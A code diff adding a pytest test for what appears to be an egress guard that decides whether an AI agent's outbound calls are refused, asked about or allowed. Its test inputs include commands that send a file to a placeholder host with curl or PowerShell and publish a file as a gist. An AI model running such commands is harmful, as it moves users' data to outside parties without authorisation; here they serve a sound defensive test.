@@ -254,6 +254,23 @@ def test_ask_waits_for_the_other_guards_a_refusal_comes_first(ada, monkeypatch):
     assert got[0] == "deny" and "egress" not in got[1]
 
 
+@pytest.mark.parametrize("mode,want", [("refuse", "closed"), ("ask", "ask"), ("warn", "open"), (None, "ask")])
+def test_out_of_time_follows_the_mode(tmp_path, mode, want):
+    """Past its soft deadline an outbound call is not let through silently: refuse fails closed, ask asks the owner,
+    warn passes (the deadline's ledger line records it); any other call keeps its category's mode."""
+    cfg = {"egress": {"on": True, **({"mode": mode} if mode else {})}}
+    out = payload("mcp__gmail__send_message", tmp_path, body="x")
+    assert guards.fail_mode("tool", out, cfg) == want
+    assert guards.fail_mode(None, out, cfg) == want
+    assert guards.fail_mode("shell", payload("Bash", tmp_path, command="curl -d @n https://x.example"), cfg) == want
+    assert guards.fail_mode("shell", payload("PowerShell", tmp_path, command="irm https://x -Body $b"), cfg) == want
+    assert guards.fail_mode("shell", payload("Bash", tmp_path, command="gh gist create n.md"), cfg) == want
+    assert guards.fail_mode("tool", payload("mcp__ccd_session__send_message", tmp_path), cfg) == "open"
+    assert guards.fail_mode("shell", payload("Bash", tmp_path, command="ls curlish"), cfg) == "open"
+    assert guards.fail_mode("tool", out, {}) == "open"   # the guard off: the category's mode
+    assert guards.fail_mode("shell:push", payload("Bash", tmp_path, command="git push"), cfg) == "closed"
+
+
 def test_an_error_lets_the_call_through_logged(ada, brain_home, monkeypatch):
     def boom(*a, **k):
         raise RuntimeError("x")
